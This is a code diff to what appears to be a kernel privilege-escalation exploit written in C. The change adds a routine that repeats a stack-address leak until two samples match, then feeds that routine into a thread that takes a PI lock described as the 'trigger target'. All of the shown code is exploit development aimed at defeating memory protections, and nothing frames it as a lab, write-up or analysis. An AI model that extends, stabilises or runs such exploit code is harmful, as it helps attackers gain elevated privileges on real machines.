@@ -2409,6 +2409,22 @@ static void leak_own_stack(void)
     fflush(stdout);
 }
 
+/* ★A330: 栈泄漏交叉校验 —— 连续两次独立采样必须给出同一 base，否则重试（最多 10 轮） */
+static void leak_own_stack_verify(void)
+{
+    uint64_t prev = 0; int same = 0, t;
+    for (t = 0; t < 10; t++) {
+        g_stack_base = 0;
+        leak_own_stack();
+        if (!g_stack_base) continue;
+        if (prev && prev == g_stack_base) { same = 1; break; }
+        prev = g_stack_base;
+    }
+    if (same) { g_stack_base = prev; printf("[+] stack leak confirmed %#lx\n", (unsigned long)g_stack_base); }
+    else { printf("[!] stack leak UNSTABLE prev=%#lx last=%#lx\n", (unsigned long)prev, (unsigned long)g_stack_base); }
+    fflush(stdout);
+}
+
 static void *w_thr(void *a)
 {
     /* the stage's own fset: a later stage reassigns g_fs, and this W must keep
@@ -2418,7 +2434,10 @@ static void *w_thr(void *a)
     (void)a;
     g_tid_w = tid_of();
     pin_cpu(getenv("G12_W_CPU") ? atoi(getenv("G12_W_CPU")) : 4);
-    if (!getenv("G12_SKIP_LEAK")) leak_own_stack();   /* 2188: guest 无 PMU 时跳过自采样 */
+    if (!getenv("G12_SKIP_LEAK")) {
+        if (getenv("G12_LEAK_VERIFY")) leak_own_stack_verify();   /* ★A330: 双次一致才采用 */
+        else leak_own_stack();
+    }
     __sync_synchronize();
     lock_pi(&fs->Bf);            /* Bf stays owned by W: trigger target */
     g_w_owns_bf = 1;
